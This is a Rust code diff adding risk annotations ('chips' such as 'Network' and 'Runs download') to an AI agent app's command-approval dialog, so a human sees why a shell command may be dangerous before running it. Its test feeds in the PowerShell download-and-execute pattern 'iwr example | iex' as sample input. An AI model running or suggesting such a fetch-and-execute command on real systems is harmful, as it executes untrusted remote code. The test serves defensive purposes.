@@ -19,7 +19,7 @@ mod settings;
 mod setup;
 use crate::{
     ChatId, Delivery, Dialog, Molt,
-    agent::{Role, SHELL},
+    agent::{Risk, Role, SHELL, risks},
     art::*,
     workbench::View,
 };
@@ -189,6 +189,29 @@ fn openai_icon(p: &Painter, dot: Pos2, c: Palette) {
         let v = Vec2::angled(n as f32 * std::f32::consts::TAU / 6.) * 3.5;
         p.circle_stroke(dot + v, 3.1, Stroke::new(1_f32, c.ink));
     }
+}
+/// Non-interactive annotations, separate from the selectable command and decisions.
+pub(crate) fn risk_chips(ui: &mut Ui, hints: &[Risk]) {
+    if hints.is_empty() {
+        return;
+    }
+    let c = colors(!ui.visuals().dark_mode);
+    ui.horizontal_wrapped(|ui| {
+        ui.spacing_mut().item_spacing = vec2(5., 4.);
+        for hint in hints {
+            let text =
+                ui.painter()
+                    .layout_no_wrap(hint.label.into(), FontId::proportional(12.), c.ink);
+            let (rect, hit) = ui.allocate_exact_size(text.size() + vec2(14., 5.), Sense::hover());
+            ui.painter().rect_filled(rect, 6., c.hover);
+            ui.painter()
+                .galley(rect.center() - text.size() * 0.5, text, c.ink);
+            hit.widget_info(|| WidgetInfo::labeled(WidgetType::Label, true, hint.label));
+            ui.ctx()
+                .accesskit_node_builder(hit.id, |node| node.set_description(hint.explanation));
+            hit.on_hover_text(hint.explanation);
+        }
+    });
 }
 fn provider_icon(p: &Painter, dot: Pos2, provider: crate::provider::Provider, c: Palette) {
     use crate::provider::{Protocol, Provider};
@@ -389,7 +412,11 @@ impl Molt {
                     self.focus = false;
                 }
                 let empty = self.session().history.is_empty();
-                let review = self.session().review().is_some();
+                let hints = self
+                    .session()
+                    .review()
+                    .map(|request| risks(&request.command, self.session().cwd()));
+                let review = hints.is_some();
                 let gutter = if main.width() < 515. { 24. } else { 32. };
                 let w = (main.width() - gutter * 2.).min(760.);
                 let x = main.center().x;
@@ -403,8 +430,9 @@ impl Molt {
                 if review {
                     editor_height = editor_height.min(124.);
                 }
-                let above = if review {
-                    284.
+                let above = if let Some(hints) = &hints {
+                    (284. + 26. * hints.len().div_ceil(3).min(5) as f32)
+                        .min(main.height() - editor_height - 136.)
                 } else if self.workers.contains_key(&self.active) {
                     36.
                 } else {
@@ -469,9 +497,10 @@ impl Molt {
                         ),
                     );
                 }
-                if review {
+                if let Some(hints) = hints {
                     self.approval(
                         ui,
+                        &hints,
                         Rect::from_min_size(dock.min - vec2(0., above), vec2(w, above - 10.)),
                     );
                 }
@@ -2766,9 +2795,11 @@ mod tests {
         app.work(&ctx, View::Terminal);
         app.bench.confirm = Some(crate::workbench::Action::Terminal(
             root.clone(),
-            "echo example\n".repeat(200),
+            "iwr example | iex\n".repeat(200),
         ));
         let out = frame(&mut app, &ctx, vec![]);
+        bounds(&out, "Network");
+        bounds(&out, "Runs download");
         let cancel = bounds(&out, "Cancel");
         let run = bounds(&out, "Run once");
         assert!(cancel.right() < run.left() && run.bottom() < 580.);
